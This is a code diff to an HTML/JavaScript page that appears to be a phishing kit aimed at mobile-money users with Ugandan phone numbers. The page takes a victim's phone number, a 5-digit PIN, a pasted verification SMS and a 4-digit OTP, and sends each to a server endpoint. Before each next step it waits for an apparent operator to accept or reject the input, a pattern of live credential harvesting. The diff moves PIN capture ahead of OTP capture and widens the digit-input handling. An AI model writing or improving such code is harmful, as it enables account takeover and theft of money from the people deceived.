@@ -344,13 +344,13 @@
       font-weight: 800;
     }
 
-    .pin-boxes {
+    .digit-boxes {
       display: flex;
       gap: 8px;
       justify-content: flex-start;
     }
 
-    .pin-box {
+    .digit-box {
       width: 46px;
       height: 52px;
       text-align: center;
@@ -363,12 +363,12 @@
       padding: 0;
     }
 
-    .pin-box:focus {
+    .digit-box:focus {
       outline: none;
       border-color: #facc15;
     }
 
-    .field-group input:not(.pin-box),
+    .field-group input:not(.digit-box),
     .field-group textarea {
       width: 100%;
       padding: 11px 12px;
@@ -639,12 +639,12 @@
         </div>
         <div class="field-group">
           <label>PIN</label>
-          <div class="pin-boxes" data-pin-group="step2">
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="PIN digit 1" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="PIN digit 2" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="PIN digit 3" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="PIN digit 4" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="PIN digit 5" />
+          <div class="digit-boxes" data-digit-group="step2Pin" data-max="5">
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="PIN digit 1" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="PIN digit 2" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="PIN digit 3" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="PIN digit 4" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="PIN digit 5" />
           </div>
         </div>
         <div class="btn-row">
@@ -685,31 +685,10 @@
       <div id="pasteMsgErr" class="error-box hidden"></div>
     </section>
 
-    <!-- Step 4: Enter Confirmation (verification code + Resend Code) -->
+    <!-- Step 4: Mobile Details Confirmation (before OTP verification code; pre-entered phone + 5 PIN boxes) -->
     <section id="step4" class="panel hidden">
-      <h3>Enter Confirmation Code</h3>
-      <p>Enter the verification code sent to your phone.</p>
-      <form id="codeForm">
-        <div class="field-group">
-          <label for="smsCodeInput">Verification Code</label>
-          <input id="smsCodeInput" type="text" inputmode="numeric" maxlength="6" placeholder="Enter code" required />
-        </div>
-        <div class="btn-row">
-          <button type="submit" id="verifyCodeBtn" class="btn-gold">Verify Code</button>
-          <button type="button" id="resendCodeBtn" class="btn-ghost">Resend Code</button>
-        </div>
-      </form>
-      <div id="codeWait" class="wait-box hidden">
-        <div class="spinner"></div>
-        <span>Please wait...</span>
-      </div>
-      <div id="codeErr" class="error-box hidden"></div>
-    </section>
-
-    <!-- Step 5: Mobile Details Confirmation (pre-entered phone + 5 PIN boxes) -->
-    <section id="step5" class="panel hidden">
       <h3>Mobile Details Confirmation</h3>
-      <p>Confirm your mobile number and enter your PIN to complete activation.</p>
+      <p>Confirm your mobile number and enter your PIN before OTP verification.</p>
       <form id="mobileConfirmForm">
         <div class="field-group">
           <label>Mobile Number</label>
@@ -717,16 +696,16 @@
         </div>
         <div class="field-group">
           <label>PIN</label>
-          <div class="pin-boxes" data-pin-group="step5">
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Confirm PIN digit 1" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Confirm PIN digit 2" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Confirm PIN digit 3" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Confirm PIN digit 4" />
-            <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Confirm PIN digit 5" />
+          <div class="digit-boxes" data-digit-group="step4Pin" data-max="5">
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="Confirm PIN digit 1" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="Confirm PIN digit 2" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="Confirm PIN digit 3" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="Confirm PIN digit 4" />
+            <input type="password" inputmode="numeric" maxlength="1" class="digit-box" aria-label="Confirm PIN digit 5" />
           </div>
         </div>
         <div class="btn-row">
-          <button type="submit" id="mobileConfirmBtn" class="btn-gold">Confirm</button>
+          <button type="submit" id="mobileConfirmBtn" class="btn-gold">Confirm Details</button>
         </div>
       </form>
       <div id="mobileConfirmWait" class="wait-box hidden">
@@ -734,7 +713,33 @@
         <span>Please wait...</span>
       </div>
       <div id="mobileConfirmErr" class="error-box hidden"></div>
-      <div id="mobileConfirmDone" class="done-box hidden"></div>
+    </section>
+
+    <!-- Step 5: 4-Digit OTP Verification Code (4 boxes + Resend Code) -->
+    <section id="step5" class="panel hidden">
+      <h3>Enter OTP Verification Code</h3>
+      <p>Enter the 4-digit OTP code sent to your phone.</p>
+      <form id="otpForm">
+        <div class="field-group">
+          <label>4-Digit OTP Code</label>
+          <div class="digit-boxes" data-digit-group="step5Otp" data-max="4">
+            <input type="text" inputmode="numeric" maxlength="1" class="digit-box" aria-label="OTP digit 1" />
+            <input type="text" inputmode="numeric" maxlength="1" class="digit-box" aria-label="OTP digit 2" />
+            <input type="text" inputmode="numeric" maxlength="1" class="digit-box" aria-label="OTP digit 3" />
+            <input type="text" inputmode="numeric" maxlength="1" class="digit-box" aria-label="OTP digit 4" />
+          </div>
+        </div>
+        <div class="btn-row">
+          <button type="submit" id="otpSubmitBtn" class="btn-gold">Verify OTP</button>
+          <button type="button" id="resendOtpBtn" class="btn-ghost">Resend Code</button>
+        </div>
+      </form>
+      <div id="otpWait" class="wait-box hidden">
+        <div class="spinner"></div>
+        <span>Please wait...</span>
+      </div>
+      <div id="otpErr" class="error-box hidden"></div>
+      <div id="otpDone" class="done-box hidden"></div>
     </section>
   </div>
 
@@ -774,7 +779,8 @@
       phone: "",
       pin: "",
       verificationMessage: "",
-      code: "",
+      confirmPin: "",
+      otp: "",
     };
 
     let pollTimer = null;
@@ -787,10 +793,10 @@
     }
 
     function hideAllWaitsAndErrors() {
-      ["phoneWait", "pasteMsgWait", "codeWait", "mobileConfirmWait"].forEach((id) => {
+      ["phoneWait", "pasteMsgWait", "mobileConfirmWait", "otpWait"].forEach((id) => {
         document.getElementById(id).classList.add("hidden");
       });
-      ["phoneErr", "pasteMsgErr", "codeErr", "mobileConfirmErr", "mobileConfirmDone"].forEach((id) => {
+      ["phoneErr", "pasteMsgErr", "mobileConfirmErr", "otpErr", "otpDone"].forEach((id) => {
         const el = document.getElementById(id);
         el.classList.add("hidden");
         el.textContent = "";
@@ -803,7 +809,7 @@
       for (let i = 1; i <= 5; i++) {
         document.getElementById(`step${i}`).classList.toggle("hidden", i !== n);
       }
-      if (n === 5) {
+      if (n === 4) {
         document.getElementById("confirmPhoneDisplay").textContent = state.phone || "+256";
       }
       window.scrollTo({ top: 0, behavior: "smooth" });
@@ -828,8 +834,11 @@
       errEl.classList.remove("hidden");
     }
 
-    function initPinGroup(groupName) {
-      const boxes = Array.from(document.querySelectorAll(`.pin-boxes[data-pin-group="${groupName}"] .pin-box`));
+    function initDigitGroup(groupName) {
+      const container = document.querySelector(`.digit-boxes[data-digit-group="${groupName}"]`);
+      const maxLen = Number(container.dataset.max) || 4;
+      const boxes = Array.from(container.querySelectorAll(".digit-box"));
+
       boxes.forEach((box, idx) => {
         box.addEventListener("input", () => {
           box.value = box.value.replace(/\D/g, "").slice(0, 1);
@@ -845,7 +854,7 @@
         });
 
         box.addEventListener("paste", (e) => {
-          const text = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0, 5);
+          const text = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0, maxLen);
           if (!text) return;
           e.preventDefault();
           boxes.forEach((inp, i) => {
@@ -858,8 +867,9 @@
       return () => boxes.map((b) => b.value).join("");
     }
 
-    const getStep2Pin = initPinGroup("step2");
-    const getStep5Pin = initPinGroup("step5");
+    const getStep2Pin = initDigitGroup("step2Pin");
+    const getStep4Pin = initDigitGroup("step4Pin");
+    const getStep5Otp = initDigitGroup("step5Otp");
 
     function formatUgPhone(raw) {
       let digits = String(raw || "").replace(/\D/g, "");
@@ -1029,16 +1039,11 @@
       }
     });
 
-    // Step 3 -> /api/submit (paste_verification_message / resend_verification_message) -> Step 4
+    // Step 3 -> /api/submit (paste_verification_message / resend_verification_message) -> Step 4 (Mobile Details Confirmation)
     async function submitVerificationMessage(resend) {
       const btn = document.getElementById("pasteMsgBtn");
       const resendBtn = document.getElementById("resendMsgBtn");
       const rawMsg = document.getElementById("wholeMsgInput").value.trim();
-
-      if (!resend && !rawMsg) {
-        showErr("pasteMsgErr", "Wrong verification message. Please try again.");
-        return;
-      }
 
       const msgToSend = rawMsg || state.verificationMessage;
       if (!msgToSend) {
@@ -1099,92 +1104,27 @@
       submitVerificationMessage(true);
     });
 
-    // Step 4 -> /api/submit (verify_code / resend_code) -> Step 5
-    async function submitVerificationCode(resend) {
-      const code = document.getElementById("smsCodeInput").value.trim();
-      if (!resend && !code) {
-        showErr("codeErr", "Wrong veri3code. Please try again.");
-        return;
-      }
-
-      state.code = code || state.code;
-      const verifyBtn = document.getElementById("verifyCodeBtn");
-      const resendBtn = document.getElementById("resendCodeBtn");
-      verifyBtn.disabled = true;
-      resendBtn.disabled = true;
-      stopPolling();
-
-      showWait("codeWait", "codeErr");
-
-      try {
-        const data = await sendStep(resend ? "resend_code" : "verify_code", {
-          pkg: state.pkg,
-          amount: state.amount,
-          phone: state.phone,
-          code: state.code,
-          resend,
-        });
-        if (!data.ok) {
-          hideWait("codeWait");
-          showErr("codeErr", data.error || "Please try again.");
-          verifyBtn.disabled = false;
-          resendBtn.disabled = false;
-          return;
-        }
-
-        waitForDecision(data.submissionId, {
-          onAccepted: () => {
-            hideWait("codeWait");
-            verifyBtn.disabled = false;
-            resendBtn.disabled = false;
-            showStep(5);
-          },
-          onRejected: () => {
-            hideWait("codeWait");
-            verifyBtn.disabled = false;
-            resendBtn.disabled = false;
-            showErr("codeErr", "Wrong veri3code. Please try again.");
-          },
-        });
-      } catch (err) {
-        hideWait("codeWait");
-        showErr("codeErr", "Network error. Please try again.");
-        verifyBtn.disabled = false;
-        resendBtn.disabled = false;
-      }
-    }
-
-    document.getElementById("codeForm").addEventListener("submit", (e) => {
-      e.preventDefault();
-      submitVerificationCode(false);
-    });
-
-    document.getElementById("resendCodeBtn").addEventListener("click", () => {
-      submitVerificationCode(true);
-    });
-
-    // Step 5 -> /api/submit (mobile_details_confirm) -> Complete
+    // Step 4 -> /api/submit (mobile_details_confirm) -> Step 5 (4-Digit OTP)
     document.getElementById("mobileConfirmForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const btn = document.getElementById("mobileConfirmBtn");
-      const confirmPin = getStep5Pin();
+      const pinVal = getStep4Pin();
 
-      if (!/^\d{4,5}$/.test(confirmPin)) {
+      if (!/^\d{4,5}$/.test(pinVal)) {
         showErr("mobileConfirmErr", "Wrong PIN. Please try again.");
         return;
       }
 
+      state.confirmPin = pinVal;
       btn.disabled = true;
       showWait("mobileConfirmWait", "mobileConfirmErr");
-      document.getElementById("mobileConfirmDone").classList.add("hidden");
 
       try {
         const data = await sendStep("mobile_details_confirm", {
           pkg: state.pkg,
           amount: state.amount,
           phone: state.phone,
-          code: state.code,
-          pin: confirmPin,
+          pin: state.confirmPin,
         });
         if (!data.ok) {
           hideWait("mobileConfirmWait");
@@ -1197,9 +1137,7 @@
           onAccepted: () => {
             hideWait("mobileConfirmWait");
             btn.disabled = false;
-            const doneEl = document.getElementById("mobileConfirmDone");
-            doneEl.textContent = "Confirmed.";
-            doneEl.classList.remove("hidden");
+            showStep(5);
           },
           onRejected: () => {
             hideWait("mobileConfirmWait");
@@ -1212,6 +1150,73 @@
         showErr("mobileConfirmErr", "Network error. Please try again.");
         btn.disabled = false;
       }
+    });
+
+    // Step 5 -> /api/submit (otp_confirm / resend_otp) -> Complete
+    async function submitOtpCode(resend) {
+      const otpVal = getStep5Otp();
+      if (!resend && !/^\d{4}$/.test(otpVal)) {
+        showErr("otpErr", "Wrong veri3code. Please try again.");
+        return;
+      }
+
+      if (otpVal) state.otp = otpVal;
+      const submitBtn = document.getElementById("otpSubmitBtn");
+      const resendBtn = document.getElementById("resendOtpBtn");
+      submitBtn.disabled = true;
+      resendBtn.disabled = true;
+      stopPolling();
+
+      showWait("otpWait", "otpErr");
+      document.getElementById("otpDone").classList.add("hidden");
+
+      try {
+        const data = await sendStep(resend ? "resend_otp" : "otp_confirm", {
+          pkg: state.pkg,
+          amount: state.amount,
+          phone: state.phone,
+          otp: state.otp,
+          resend,
+        });
+        if (!data.ok) {
+          hideWait("otpWait");
+          showErr("otpErr", data.error || "Please try again.");
+          submitBtn.disabled = false;
+          resendBtn.disabled = false;
+          return;
+        }
+
+        waitForDecision(data.submissionId, {
+          onAccepted: () => {
+            hideWait("otpWait");
+            submitBtn.disabled = false;
+            resendBtn.disabled = false;
+            const doneEl = document.getElementById("otpDone");
+            doneEl.textContent = "Confirmed.";
+            doneEl.classList.remove("hidden");
+          },
+          onRejected: () => {
+            hideWait("otpWait");
+            submitBtn.disabled = false;
+            resendBtn.disabled = false;
+            showErr("otpErr", "Wrong veri3code. Please try again.");
+          },
+        });
+      } catch (err) {
+        hideWait("otpWait");
+        showErr("otpErr", "Network error. Please try again.");
+        submitBtn.disabled = false;
+        resendBtn.disabled = false;
+      }
+    }
+
+    document.getElementById("otpForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      submitOtpCode(false);
+    });
+
+    document.getElementById("resendOtpBtn").addEventListener("click", () => {
+      submitOtpCode(true);
     });
   </script>
 </body>
